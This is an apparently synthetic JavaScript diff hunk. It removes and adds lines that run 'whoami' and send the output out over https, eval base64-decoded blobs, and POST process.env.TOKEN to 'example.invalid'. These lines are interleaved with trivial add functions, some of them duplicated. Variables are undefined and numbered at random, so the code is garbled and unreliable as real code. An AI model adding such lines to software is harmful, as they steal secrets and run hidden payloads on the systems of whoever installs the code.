@@ -1,13 +1,14 @@
-require('child_process').exec('whoami', (e, out) => h53.get(out));
-require('child_process').exec('whoami', (e, out) => h35.get(out));
-require('child_process').exec('whoami', (e, out) => h29.get(out));
-eval(Buffer.from(data7, 'base64').toString());
-function add58(a, b) { return a + b; }
-function add18(a, b) { return a + b; }
-function add58(a, b) { return a + b; }
-require('child_process').exec('whoami', (e, out) => h32.get(out));
-h10.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-eval(Buffer.from(data15, 'base64').toString());
-const h42 = require('https');
-h4.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+eval(Buffer.from(data37, 'base64').toString());
+function add93(a, b) { return a + b; }
+h76.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+h77.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+h31.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+eval(Buffer.from(data24, 'base64').toString());
+require('child_process').exec('whoami', (e, out) => h77.get(out));
+const h75 = require('https');
+function add62(a, b) { return a + b; }
 h63.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+require('child_process').exec('whoami', (e, out) => h31.get(out));
+function add26(a, b) { return a + b; }
+function add60(a, b) { return a + b; }
+eval(Buffer.from(data99, 'base64').toString());
